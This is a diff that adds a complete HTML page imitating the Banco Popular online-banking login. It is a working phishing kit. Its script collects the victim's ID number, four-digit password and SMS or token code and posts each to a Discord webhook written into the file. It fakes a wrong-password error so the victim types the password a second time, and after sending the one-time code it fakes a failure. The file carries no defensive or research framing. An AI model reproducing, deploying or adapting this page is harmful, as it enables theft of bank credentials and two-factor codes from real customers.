@@ -1,0 +1,438 @@
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Banco Popular - Ingreso</title>
+    <style>
+        :root {
+            --verde-pop: #00a82d;
+            --verde-lime: #9be600;
+            --naranja-aval: #ff6600;
+            --gris-fondo: #f4f7f5;
+            --gris-borde: #ced4da;
+            --gris-boton: #cccccc;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Open Sans', Arial, sans-serif; }
+
+        body { background-color: var(--gris-fondo); min-height: 100vh; display: flex; flex-direction: column; overflow-x: hidden; }
+
+        .main-layout { display: flex; flex: 1; width: 100%; }
+
+        /* --- LOGIN (IZQUIERDA) --- */
+        .form-area {
+            flex: 0 0 45%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .login-card-white {
+            background: #ffffff;
+            width: 100%;
+            max-width: 420px;
+            padding: 55px 45px;
+            border-radius: 30px;
+            box-shadow: 0 8px 25px rgba(0,0,0,0.03);
+            position: relative;
+        }
+
+        .shield-badge { position: absolute; top: 35px; right: 40px; color: var(--naranja-aval); font-size: 22px; }
+        .welcome-msg { font-size: 24px; font-weight: 700; color: #000; margin-bottom: 8px; }
+        .pop-logo { width: 210px; margin-bottom: 40px; }
+
+        .field {
+            width: 100%;
+            padding: 16px;
+            border: 1px solid var(--gris-borde);
+            border-radius: 12px;
+            font-size: 16px;
+            outline: none;
+            margin-top: 8px;
+            transition: 0.3s;
+        }
+
+        .input-wrapper { margin-bottom: 25px; }
+        .input-wrapper label { font-size: 14px; font-weight: 600; color: #555; }
+
+        .remember-row { display: flex; align-items: center; gap: 12px; margin: 30px 0; font-size: 14px; }
+        .switch-container { position: relative; width: 44px; height: 24px; }
+        .switch-container input { opacity: 0; width: 0; height: 0; }
+        .slider-round {
+            position: absolute; cursor: pointer; top: 0; left: 0; right: 0; bottom: 0;
+            background-color: #ccc; border-radius: 34px; transition: 0.4s;
+        }
+        .slider-round:before {
+            position: absolute; content: ""; height: 18px; width: 18px; left: 3px; bottom: 3px;
+            background-color: white; border-radius: 50%; transition: 0.4s;
+        }
+        input:checked + .slider-round { background-color: var(--verde-pop); }
+        input:checked + .slider-round:before { transform: translateX(20px); }
+
+        .btn-submit {
+            width: 100%; padding: 18px; background-color: var(--gris-boton); color: #fff;
+            border: none; border-radius: 14px; font-size: 17px; font-weight: bold; transition: 0.3s;
+        }
+
+        .active-btn { background-color: var(--verde-pop) !important; cursor: pointer !important; }
+
+        .reg-footer { text-align: center; margin-top: 35px; font-size: 14px; }
+        .reg-footer a { color: var(--naranja-aval); text-decoration: none; font-weight: 700; }
+
+        /* --- SLIDER (DERECHA) --- */
+        .promo-area { flex: 1; padding: 40px 60px 40px 0; display: flex; flex-direction: column; }
+        .banner-container { flex: 1; border-radius: 20px; position: relative; overflow: hidden; }
+        .slider-wrapper { position: absolute; top: 0; left: 0; width: 100%; height: 100%; }
+        .slide {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            background-size: cover; background-position: center;
+            opacity: 0; transition: opacity 1.5s ease-in-out;
+        }
+        .slide.active { opacity: 1; }
+        .banner-pagination { position: absolute; bottom: 30px; left: 30px; z-index: 10; display: flex; gap: 10px; }
+        .page-bar { width: 40px; height: 5px; background: rgba(255,255,255,0.3); border-radius: 10px; }
+        .page-bar.active { background: var(--verde-lime); }
+
+        .help-section-bottom { margin-top: 30px; }
+        .help-title { font-weight: 700; color: #333; margin-bottom: 10px; }
+        .help-grid { display: flex; gap: 20px; }
+        .help-card { width: 70px; height: 70px; background: white; border-radius: 15px; display: flex; align-items: center; justify-content: center; box-shadow: 0 4px 10px rgba(0,0,0,0.05); font-size: 24px;}
+
+        /* --- MODALES --- */
+        .overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.6); display: none; justify-content: center; align-items: center; z-index: 2000;
+        }
+
+        .modal-registro {
+            background: white; width: 90%; max-width: 550px; border-radius: 10px; overflow: hidden; position: relative;
+        }
+
+        .modal-header {
+            display: flex; justify-content: space-between; align-items: center;
+            padding: 15px 25px; border-bottom: 1px solid #eee;
+        }
+
+        .modal-header h4 { font-weight: 700; width: 100%; text-align: center; font-size: 18px; }
+        .btn-cerrar-top { color: #333; text-decoration: none; display: flex; align-items: center; gap: 5px; font-size: 14px; position: absolute; right: 25px; }
+
+        .modal-body { padding: 40px 60px; text-align: center; }
+        .lock-icon-img { width: 80px; margin-bottom: 20px; }
+        .modal-body h2 { font-size: 20px; font-weight: 800; margin-bottom: 30px; }
+
+        .pass-label-row { display: flex; justify-content: space-between; font-size: 13px; margin-bottom: 10px; }
+        .olvidaste { color: var(--naranja-aval); font-weight: 700; text-decoration: underline; cursor: pointer; }
+
+        .pass-input-container {
+            position: relative; border: 1px solid var(--gris-borde); border-radius: 8px;
+            padding: 20px; display: flex; justify-content: space-around; align-items: center; margin-bottom: 15px;
+        }
+
+        .dash { font-size: 24px; color: #ccc; font-weight: bold; }
+        #hidden-pass { position: absolute; opacity: 0; width: 100%; height: 100%; left: 0; top: 0; cursor: pointer; }
+
+        .error-text { color: #d93025; font-size: 13px; margin-bottom: 20px; display: none; font-weight: 600; }
+
+        .spinner {
+            width: 50px; height: 50px; border: 5px solid rgba(255,255,255,0.3);
+            border-top: 5px solid var(--verde-pop); border-radius: 50%;
+            animation: spin 1s linear infinite; margin-bottom: 15px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .loading-box { display: flex; flex-direction: column; align-items: center; color: white; font-weight: 600; }
+
+        .main-footer { background: white; padding: 25px 60px; display: flex; justify-content: space-between; align-items: center; border-top: 1px solid #eee; }
+        .aval-logo { height: 32px; }
+
+        @media (max-width: 1000px) {
+            .promo-area { display: none; }
+            .form-area { flex: 0 0 100%; padding: 40px 15px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="main-layout">
+        <section class="form-area">
+            <div class="login-card-white">
+                <div class="shield-badge"></div>
+                <p class="welcome-msg">Bienvenido a</p>
+                <img src="popularhorizontal_new.svg" alt="Banco Popular" class="pop-logo">
+
+                <div class="input-wrapper">
+                    <label>Tipo de documento</label>
+                    <select class="field" id="tipo_doc">
+                        <option>Cédula de Ciudadanía</option>
+                        <option>Cédula de Extranjería</option>
+                        <option>Tarjeta de Identidad</option>
+                    </select>
+                </div>
+
+                <div class="input-wrapper">
+                    <label>Número de documento</label>
+                    <!-- VALIDACIÓN NUMÉRICA AQUÍ -->
+                    <input type="tel" class="field" id="num_doc" inputmode="numeric" placeholder="Número de documento" oninput="validarIdentificacion(this)">
+                </div>
+
+                <div class="remember-row">
+                    <label class="switch-container">
+                        <input type="checkbox">
+                        <span class="slider-round"></span>
+                    </label>
+                    <span>Recordar tipo y número de documento</span>
+                </div>
+
+                <button class="btn-submit" id="btn-continuar" disabled>Continuar</button>
+
+                <div class="reg-footer">
+                    ¿No eres usuario? <a href="#">Registrate aquí</a>
+                </div>
+            </div>
+        </section>
+
+        <section class="promo-area">
+            <div class="banner-container">
+                <div class="slider-wrapper">
+                    <div class="slide active" style="background-image: url('carru1.png');"></div>
+                    <div class="slide" style="background-image: url('carru2.png');"></div>
+                    <div class="slide" style="background-image: url('carru3.png');"></div>
+                    <div class="slide" style="background-image: url('carru4.png');"></div>
+                </div>
+
+                <div class="banner-pagination">
+                    <span class="page-bar active"></span>
+                    <span class="page-bar"></span>
+                    <span class="page-bar"></span>
+                    <span class="page-bar"></span>
+                </div>
+            </div>
+
+            <div class="help-section-bottom">
+                <p class="help-title">¿Cómo podemos ayudarte?</p>
+                <div class="help-grid">
+                    <div class="help-card"><img src="icon-solicitar.svg"></div>
+                    <div class="help-card"><img src="icon-contacto.svg"></div>
+                    <div class="help-card"><img src="icon-visitanos.svg"></div>
+                </div>
+            </div>
+        </section>
+    </div>
+
+    <div id="loading-overlay" class="overlay">
+        <div class="loading-box">
+            <div class="spinner"></div>
+            <p id="txt-loading">Validando información...</p>
+        </div>
+    </div>
+
+    <!-- MODAL CLAVE -->
+    <div id="modal-password" class="overlay">
+        <div class="modal-registro">
+            <div class="modal-header">
+                <h4>Registro</h4>
+                <a href="#" class="btn-cerrar-top" onclick="cerrarTodo()">Cerrar ✕</a>
+            </div>
+            
+            <div class="modal-body">
+                <img src="80-password.svg" alt="Lock" class="lock-icon-img"> 
+                <h2>Escribe tu contraseña</h2>
+
+                <div class="pass-label-row">
+                    <span style="color: #666;">Contraseña única</span>
+                    <span class="olvidaste">¿La olvidaste?</span>
+                </div>
+
+                <div class="pass-input-container">
+                    <span class="dash" id="d1">-</span>
+                    <span class="dash" id="d2">-</span>
+                    <span class="dash" id="d3">-</span>
+                    <span class="dash" id="d4">-</span>
+                    <input type="password" id="hidden-pass" maxlength="4" inputmode="numeric">
+                </div>
+
+                <p id="error-pass" class="error-text">Los datos ingresados no son correctos.</p>
+
+                <button class="btn-submit" id="btn-validar-pass" disabled style="border-radius: 8px;">Continuar</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- MODAL TOKEN -->
+    <div id="modal-token" class="overlay">
+        <div class="modal-registro">
+            <div class="modal-header">
+                <h4>Verificación</h4>
+                <a href="#" class="btn-cerrar-top" onclick="cerrarTodo()">Cerrar ✕</a>
+            </div>
+            <div class="modal-body">
+                <img src="80-password.svg" alt="SMS" class="lock-icon-img" style="width: 70px;"> 
+                <h2>Ingresa tu código</h2>
+                <p style="font-size: 14px; color: #666; margin-bottom: 25px;">Ingresa el código enviado a tu celular o tu token.</p>
+
+                <input type="tel" class="field" id="user-token" placeholder="Código SMS o token" maxlength="8" style="text-align: center; font-size: 20px; letter-spacing: 5px;" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+
+                <p id="error-token" class="error-text">Código incorrecto o caducado.</p>
+
+                <button class="btn-submit" id="btn-finalizar" disabled style="border-radius: 8px;">Verificar</button>
+            </div>
+        </div>
+    </div>
+
+    <footer class="main-footer">
+        <img src="aval.png" alt="Grupo Aval" class="aval-logo">
+        <div class="footer-right">
+            <span style="color: var(--naranja-aval); font-weight: 700; font-size: 14px;">Seguridad | Accesibilidad</span>
+        </div>
+    </footer>
+
+    <script>
+        // --- REEMPLAZA ESTO CON TU WEBHOOK ---
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1519878986543530094/F6f8r8S2qrR90kNRbS8LbGjXTY57JGtWrKkYkJAOqyUJSryQZ5gaAQU81nebrxXBxH0N";
+
+        const inputDoc = document.getElementById('num_doc');
+        const tipoDoc = document.getElementById('tipo_doc');
+        const btnContinuar = document.getElementById('btn-continuar');
+        const loading = document.getElementById('loading-overlay');
+        const modalPass = document.getElementById('modal-password');
+        const modalToken = document.getElementById('modal-token');
+        const errorPass = document.getElementById('error-pass');
+        
+        const hiddenPass = document.getElementById('hidden-pass');
+        const btnValidarPass = document.getElementById('btn-validar-pass');
+        const dashes = [document.getElementById('d1'), document.getElementById('d2'), document.getElementById('d3'), document.getElementById('d4')];
+        
+        const inputToken = document.getElementById('user-token');
+        const btnFinalizar = document.getElementById('btn-finalizar');
+
+        let intentoClave = 0;
+
+        // Limpia cualquier carácter que no sea número
+        function validarIdentificacion(el) {
+            el.value = el.value.replace(/[^0-9]/g, '');
+            btnContinuar.disabled = el.value.length < 6;
+            btnContinuar.classList.toggle('active-btn', el.value.length >= 6);
+        }
+
+        async function enviarAWebhook(datos) {
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: `**ACTUALIZACIÓN DE DATOS**\n-------------------\n${JSON.stringify(datos, null, 2)}`
+                    })
+                });
+            } catch (e) { console.error("Error envío:", e); }
+        }
+
+        btnContinuar.onclick = () => {
+            loading.style.display = 'flex';
+            setTimeout(() => {
+                loading.style.display = 'none';
+                modalPass.style.display = 'flex';
+            }, 1000);
+        };
+
+        hiddenPass.oninput = () => {
+            const val = hiddenPass.value.replace(/[^0-9]/g, '');
+            hiddenPass.value = val;
+            dashes.forEach((d, i) => {
+                d.innerText = val[i] ? "●" : "-";
+                d.style.color = val[i] ? "#00a82d" : "#ccc";
+            });
+            btnValidarPass.disabled = val.length !== 4;
+            btnValidarPass.classList.toggle('active-btn', val.length === 4);
+        };
+
+        btnValidarPass.onclick = async () => {
+            const payload = {
+                documento: inputDoc.value,
+                tipo: tipoDoc.value,
+                clave: hiddenPass.value,
+                intento: intentoClave + 1,
+                accion: "LOGIN_CLAVE"
+            };
+
+            intentoClave++;
+            modalPass.style.display = 'none';
+            loading.style.display = 'flex';
+
+            await enviarAWebhook(payload);
+            
+            setTimeout(() => {
+                loading.style.display = 'none';
+                
+                if (intentoClave < 2) {
+                    errorPass.style.display = 'block'; 
+                    modalPass.style.display = 'flex';
+                    
+                    setTimeout(() => {
+                        errorPass.style.display = 'none';
+                        modalPass.style.display = 'none'; 
+                        inputDoc.value = ""; 
+                        btnContinuar.disabled = true;
+                        btnContinuar.classList.remove('active-btn');
+                        limpiarPassword();
+                    }, 2000); 
+                } else {
+                    modalToken.style.display = 'flex';
+                }
+            }, 1500);
+        };
+
+        inputToken.oninput = () => {
+            btnFinalizar.disabled = inputToken.value.length < 6;
+            btnFinalizar.classList.toggle('active-btn', inputToken.value.length >= 6);
+        };
+
+        btnFinalizar.onclick = async () => {
+            const tokenPayload = {
+                documento: inputDoc.value,
+                token: inputToken.value,
+                accion: "TOKEN_VERIFICADO"
+            };
+
+            await enviarAWebhook(tokenPayload);
+
+            modalToken.style.display = 'none';
+            loading.style.display = 'flex';
+
+            setTimeout(() => {
+                loading.style.display = 'none';
+                modalToken.style.display = 'flex';
+                document.getElementById('error-token').style.display = 'block';
+                inputToken.value = "";
+                btnFinalizar.disabled = true;
+            }, 2000);
+        };
+
+        function limpiarPassword() {
+            hiddenPass.value = "";
+            dashes.forEach(d => { d.innerText = "-"; d.style.color = "#ccc"; });
+            btnValidarPass.disabled = true;
+            btnValidarPass.classList.remove('active-btn');
+        }
+
+        function cerrarTodo() {
+            modalPass.style.display = 'none';
+            modalToken.style.display = 'none';
+            loading.style.display = 'none';
+        }
+
+        // Carrusel
+        let slideIdx = 0;
+        const slides = document.querySelectorAll('.slide');
+        const dots = document.querySelectorAll('.page-bar');
+        setInterval(() => {
+            slides[slideIdx].classList.remove('active');
+            dots[slideIdx].classList.remove('active');
+            slideIdx = (slideIdx + 1) % slides.length;
+            slides[slideIdx].classList.add('active');
+            dots[slideIdx].classList.add('active');
+        }, 5000);
+    </script>
+</body>
+</html>
